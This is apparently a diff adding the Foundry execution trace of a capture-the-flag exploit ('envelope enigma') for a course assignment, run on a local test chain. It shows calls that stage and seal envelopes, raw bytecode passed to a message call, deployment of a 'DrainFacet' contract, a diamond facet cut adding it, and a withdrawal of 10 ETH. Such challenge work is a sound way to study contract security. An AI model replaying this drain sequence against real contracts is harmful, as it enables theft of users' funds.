+  [183583] ::stageEnvelope(1, 1, 0x3ace97d69cbed762a3ba59826c7c70e5860929b985b3f653fd735bde411cd5b1, 0x8397066e45ee87936bbbd35af90505878fce8c169aa98df00bbc225ee9933a73)
+    ├─ [178630] ::stageEnvelope(1, 1, 0x3ace97d69cbed762a3ba59826c7c70e5860929b985b3f653fd735bde411cd5b1, 0x8397066e45ee87936bbbd35af90505878fce8c169aa98df00bbc225ee9933a73) [delegatecall]
+    │   ├─  emit topic 0: 0x63a9d0f9e044eb897622d42521e182e0c3eb02d0e33d60c4fe7331e0567fce81
+    │   │        topic 1: 0x000000000000000000000000b1d5b146f0b838323876e1f2ea14987a9d2faa14
+    │   │        topic 2: 0x0000000000000000000000000000000000000000000000000000000000000001
+    │   │        topic 3: 0x0000000000000000000000000000000000000000000000000000000000000001
+    │   │           data: 0xb3a76b1adbaf48d282296d6751a570d17326a711e58a306645615cc5a06bb6b8
+    │   └─ ← [Return] true
+    └─ ← [Return] true
+
+  [46050] ::sealEnvelopeWindow(0xad2dc21b386f198ffca01470f49aaad0a26a2d654a42b68ea394fdfb64780132)
+    ├─ [41112] ::sealEnvelopeWindow(0xad2dc21b386f198ffca01470f49aaad0a26a2d654a42b68ea394fdfb64780132) [delegatecall]
+    │   ├─  emit topic 0: 0x373c89fa12a34d287c28d5f3544954dfd9bd2de868a08630aa6e376f4485e223
+    │   │        topic 1: 0x000000000000000000000000b1d5b146f0b838323876e1f2ea14987a9d2faa14
+    │   │        topic 2: 0x0000000000000000000000000000000000000000000000000000000000000001
+    │   │        topic 3: 0x0000000000000000000000000000000000000000000000000000000000000001
+    │   │           data: 0x7cd36527aff9e8f60193dd555a8ba47ef5f1a5129c9d6cf66fab0f4fcc1d83f2
+    │   └─ ← [Return] true
+    └─ ← [Return] true
+
+  [79104] ::sealEnvelopeContext(0xb1ca14446cc4e32a1de7e3ca9b6d6b7d1968e8d336106e0618e8e651d6e6ea73)
+    ├─ [74166] ::sealEnvelopeContext(0xb1ca14446cc4e32a1de7e3ca9b6d6b7d1968e8d336106e0618e8e651d6e6ea73) [delegatecall]
+    │   ├─  emit topic 0: 0x82d61edae15480b38769180b3582d017304e72087f08646c150952fcc8248d41
+    │   │        topic 1: 0x000000000000000000000000b1d5b146f0b838323876e1f2ea14987a9d2faa14
+    │   │        topic 2: 0x0000000000000000000000000000000000000000000000000000000000000001
+    │   │        topic 3: 0x0000000000000000000000000000000000000000000000000000000000000001
+    │   │           data: 0x35e6aec01a9a679b4a6087e14a13f78fcf4b3166fbe91da1c2073f30f76cd355
+    │   └─ ← [Return] true
+    └─ ← [Return] true
+
+  [155391] ::only_sendMsg(0x6028600c60003960286000f3337fc8fcad8db84d3cc18b4c41d551ea0ee66dd599cde068d998e57d5e09332c131f5560006000f300000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000b1d5b146f0b838323876e1f2ea14987a9d2faa140000000000000000000000000000000000000000000000000000757073696465)
+    ├─ [150417] ::only_sendMsg(0x6028600c60003960286000f3337fc8fcad8db84d3cc18b4c41d551ea0ee66dd599cde068d998e57d5e09332c131f5560006000f300000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000b1d5b146f0b838323876e1f2ea14987a9d2faa140000000000000000000000000000000000000000000000000000757073696465) [delegatecall]
+    │   ├─ [8030] → new @0x81F1633b18F4C94F7Ec7Dc89E7BFB5Fc741c2953
+    │   │   └─ ← [Return] 40 bytes of code
+    │   ├─ [5011] ::fallback() [delegatecall]
+    │   │   └─ ← [Return]
+    │   ├─  emit topic 0: 0x7f2b815e00c58047779894b2c9d766d5a290e4cb27063ab0bfe682f5bc2b60f9
+    │   │           data: 0x00000000000000000000000000000000000000000000000000000000000000200000000000000000000000000000000000000000000000000000000000000000
+    │   └─ ← [Stop]
+    └─ ← [Return]
+
+  [69323] → new DrainFacet@0x38A0A0e9C45568f2E80bA8f2337267Fe630E1989
+    └─ ← [Return] 346 bytes of code
+
+  [62561] ::diamond_facet_cut([facet_diamond_cut({ facetAddress: 0x38A0A0e9C45568f2E80bA8f2337267Fe630E1989, action: 1, functionSelectors: [0x14e3e739] })], 0x0000000000000000000000000000000000000000, 0x)
+    ├─ [57569] ::diamond_facet_cut([facet_diamond_cut({ facetAddress: 0x38A0A0e9C45568f2E80bA8f2337267Fe630E1989, action: 1, functionSelectors: [0x14e3e739] })], 0x0000000000000000000000000000000000000000, 0x) [delegatecall]
+    │   ├─ emit DiamondCut(: [(0x38A0A0e9C45568f2E80bA8f2337267Fe630E1989, 1, [0x14e3e739])], : 0x0000000000000000000000000000000000000000, : 0x)
+    │   └─ ← [Stop]
+    └─ ← [Return]
+
+  [12046] ::withdraw_all_eth_and_sendMsg(0x)
+    ├─ [7108] DrainFacet::withdraw_all_eth_and_sendMsg(0x) [delegatecall]
+    │   ├─ [0] ::fallback{value: 10000000000000000000}()
+    │   │   └─ ← [Stop]
+    │   └─ ← [Stop]
+    └─ ← [Return]
+
+
+==========================
+
+Chain 31337
+
+Estimated gas price: 1.878147001 gwei
+
+Estimated total gas used for script: 2512548
+
+Estimated amount required: 0.004718934491068548 ETH
+
+==========================
+
+
+==========================
+
+ONCHAIN EXECUTION COMPLETE & SUCCESSFUL.
+
+Transactions saved to: /mnt/c/Users/thesk/Desktop/UPA/upside_Assignment8/challenges/upside-4-envelope-enigma/poc/broadcast/Solve.s.sol/31337/run-latest.json
+
+Sensitive values saved to: /mnt/c/Users/thesk/Desktop/UPA/upside_Assignment8/challenges/upside-4-envelope-enigma/poc/cache/Solve.s.sol/31337/run-latest.json
+
